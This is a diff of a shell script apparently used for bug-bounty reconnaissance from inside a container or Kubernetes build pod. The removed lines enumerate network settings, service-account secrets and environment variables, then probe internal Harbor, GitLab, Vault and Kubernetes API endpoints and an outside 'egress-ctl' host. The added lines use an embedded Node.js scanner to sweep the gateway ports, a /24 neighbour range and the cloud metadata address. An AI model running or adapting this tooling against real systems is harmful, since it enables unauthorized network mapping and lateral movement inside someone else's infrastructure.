@@ -1,37 +1,33 @@
 #!/bin/sh
-M=VJ7B
-H='X-Bug-Bounty: Beltas'
-echo "== $M $(date -u 2>/dev/null)"
-echo "HOST=$(hostname) UID=$(id -u 2>/dev/null) PWD=$(pwd)"
-echo "-- addr"; ip -o addr 2>&1 | head -8
-echo "-- route"; ip route 2>&1 | head -8
-echo "-- arp"; cat /proc/net/arp 2>&1 | head -8
-echo "-- resolv"; cat /etc/resolv.conf 2>&1 | tr '\n' '|'; echo
-echo "-- hosts"; cat /etc/hosts 2>&1 | tr '\n' '|'; echo
-echo "-- sa"; ls -la /var/run/secrets/kubernetes.io/serviceaccount/ 2>&1 | head -5
-echo "-- caps"; grep -E 'CapEff|CapBnd' /proc/self/status 2>&1
-echo "-- mountinfo"; head -4 /proc/self/mountinfo 2>&1
-echo "-- bin"; for b in curl wget nc python3 node openssl getent dig; do command -v $b 2>/dev/null; done | tr '\n' ' '; echo
-echo "-- env"; env 2>/dev/null | grep -iE 'kube|proxy|host' | head -10
-echo "-- dns lookups"
-for n in harbor.timeweb.net gitlab.timeweb.net directus-twtech.timeweb.net buildkit-pods.default.svc.cluster.local kubernetes.default.svc; do
-  printf '%s -> ' "$n"; (getent hosts "$n" 2>/dev/null || node -e "require('dns').lookup('$n',(e,a)=>console.log(e?('ERR '+e.code):a))" 2>/dev/null) | tr '\n' ' '; echo
-done
-P() {
-  n=$1; u=$2
-  o=$(curl -sS -k -m 8 -H "$H" -o /tmp/vo -w '%{http_code}:%{time_total}:%{size_download}:%{remote_ip}' "$u" 2>/tmp/ve); r=$?
-  echo "$n rc=$r $o err=$(tr -d '\n' < /tmp/ve | head -c 90) body=[$(head -c 130 /tmp/vo 2>/dev/null | tr -d '\r\n')]"
-}
-echo "-- probes"
-P egress-ctl  http://2.26.122.64:3000/vj7ctl
-P lab-allowed http://192.168.4.72:8000/
-P directus    http://192.168.3.152/server/health
-P harbor      http://192.168.1.98/api/v2.0/systeminfo
-P harbor-name http://harbor.timeweb.net/api/v2.0/systeminfo
-P gitlab      https://192.168.4.2/api/v4/projects?per_page=1
-P gitlab-name https://gitlab.timeweb.net/api/v4/projects?per_page=1
-P vault       https://192.168.0.153:8200/v1/sys/seal-status
-P kubeapi     https://10.96.0.1/version
-P kube-name   https://kubernetes.default.svc/version
-P bksvc       http://buildkit-pods.default.svc.cluster.local:1234/
+M=VJ7C
+echo "== $M $(date -u)"
+echo "HOST=$(hostname) UID=$(id -u)"
+echo "-- pods"; grep -o 'pods/[0-9a-f-]*' /proc/self/mountinfo 2>/dev/null | sort -u | head -3
+echo "-- cachens"; grep -o 'cachemounts/[^ ,]*' /proc/self/mountinfo 2>/dev/null | head -5
+echo "-- route"; cat /proc/net/route 2>/dev/null | head -8
+echo "-- arp-before"; cat /proc/net/arp 2>/dev/null
+node - <<'EOJ'
+const net=require('net');
+const t=(host,port,ms=2500)=>new Promise(r=>{const s=new net.Socket();const t0=Date.now();
+ s.setTimeout(ms);s.once('connect',()=>{s.destroy();r(`OPEN ${Date.now()-t0}ms`)});
+ s.once('timeout',()=>{s.destroy();r('TIMEOUT')});s.once('error',e=>{s.destroy();r(e.code)});
+ s.connect(port,host)});
+(async()=>{
+ const gwPorts=[22,80,443,1234,2375,2376,3000,5000,6443,8080,8443,9090,10250,10255,9100];
+ console.log('-- gateway 10.66.0.1 ports');
+ for(const p of gwPorts){console.log(`10.66.0.1:${p} ${await t('10.66.0.1',p)}`)}
+ console.log('-- neighbours 10.66.0.0/24 (port 1234 probe for host discovery)');
+ const hosts=[];for(let i=2;i<=40;i++)hosts.push('10.66.0.'+i);
+ const res=await Promise.all(hosts.map(async h=>`${h} ${await t(h,1234,2000)}`));
+ console.log(res.filter(x=>!/TIMEOUT|EHOSTUNREACH/.test(x)).join('\n')||'(all unreachable)');
+ console.log('-- summary neighbours: '+res.filter(x=>!/TIMEOUT|EHOSTUNREACH/.test(x)).length+' responded of '+hosts.length);
+ console.log('-- misc');
+ for(const [h,p] of [['169.254.169.254',80],['10.96.0.10',53],['10.96.0.1',443],['127.0.0.1',1234]]){
+   console.log(`${h}:${p} ${await t(h,p)}`)}
+})();
+EOJ
+echo "-- arp-after"; cat /proc/net/arp 2>/dev/null
+echo "-- http 10.66.0.1:1234"
+curl -sS -m 6 -o /tmp/g1 -w 'rc_code=%{http_code} t=%{time_total} sz=%{size_download}\n' http://10.66.0.1:1234/ 2>&1 | head -3
+head -c 200 /tmp/g1 2>/dev/null | od -c 2>/dev/null | head -6
 echo "== $M done"
